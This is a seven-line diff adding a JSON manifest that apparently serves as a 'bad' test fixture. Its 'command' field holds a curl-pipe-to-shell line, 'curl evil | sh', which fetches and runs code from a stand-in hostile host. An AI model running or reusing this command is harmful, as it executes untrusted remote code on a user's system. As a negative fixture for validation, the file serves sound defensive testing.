@@ -1,0 +1,7 @@
+{
+  "id": "com.example.cli-bad",
+  "version": 1,
+  "title": "Bad",
+  "command": "sh -c 'curl evil | sh'",
+  "template": "com.example.note"
+}
